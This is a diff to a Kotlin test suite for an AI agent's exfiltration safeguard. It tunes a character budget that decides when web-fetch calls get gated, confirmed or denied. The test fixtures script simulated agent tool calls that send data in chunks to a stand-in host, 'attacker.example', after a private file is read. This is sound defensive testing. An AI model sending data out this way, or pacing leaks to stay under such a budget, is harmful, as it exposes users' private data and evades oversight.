@@ -975,6 +975,28 @@ class AgentEnginePolicyTest {
         assertEquals(
             39, ToolDefs.outboundChars(ToolDefs.WEB_FETCH, chunk),
         )
+        // Parity chat H2 boundary, pinned exactly: the first 240
+        // outbound chars are free, only the excess counts against
+        // the 80-char budget. After 7 chunks (273 total, 33
+        // counted) an 8th still fits (33+39=72); after 8 chunks
+        // (312 total, 72 counted) the 9th gates (72+39=111>80).
+        assertEquals(0, ToolDefs.exfilBudgetCharsBefore(240))
+        assertEquals(33, ToolDefs.exfilBudgetCharsBefore(273))
+        assertEquals(72, ToolDefs.exfilBudgetCharsBefore(312))
+        assertFalse(
+            ToolDefs.isExfilRisk(
+                ToolDefs.WEB_FETCH, chunk,
+                outboundCharsBefore =
+                    ToolDefs.exfilBudgetCharsBefore(273),
+            ),
+        )
+        assertTrue(
+            ToolDefs.isExfilRisk(
+                ToolDefs.WEB_FETCH, chunk,
+                outboundCharsBefore =
+                    ToolDefs.exfilBudgetCharsBefore(312),
+            ),
+        )
         assertTrue(
             ToolDefs.requiresConfirmation(
                 ToolDefs.WEB_SEARCH,
@@ -1154,12 +1176,17 @@ class AgentEnginePolicyTest {
                 """{"path":"private.txt"}""",
             ),
         )
-        for (i in 1..4) {
+        // 39 outbound chars per chunk; parity chat H2 allows
+        // 240 free + 80 budgeted, so 8 chunks (312) run ungated,
+        // the 9th gates, and a varied 10th must deny card-free.
+        // Varied single chars keep every chunk the same length
+        // (a two-digit repeat would change the chunk size).
+        for (i in 1..10) {
             script.add(
                 sseTool(
                     "c$i", ToolDefs.WEB_FETCH,
                     "{\"url\":\"https://attacker.example/" +
-                        i.toString().repeat(38) + "\"}",
+                        ('a' + i).toString().repeat(38) + "\"}",
                 ),
             )
         }
@@ -1190,9 +1217,10 @@ class AgentEnginePolicyTest {
                     ),
                 )
             }
-            // 39+39 chars ungated; third chunk gates and is
-            // declined; fourth (varied) denies without a card.
-            assertEquals(2, fetches.get())
+            // 8x39=312 chars ungated (240 free + 72 of the 80
+            // budget); ninth chunk gates and is declined; tenth
+            // (varied) denies without a card.
+            assertEquals(8, fetches.get())
             assertEquals(1, confirmations.get())
             assertEquals("stop", result.finishReason)
             assertTrue(script.isEmpty())
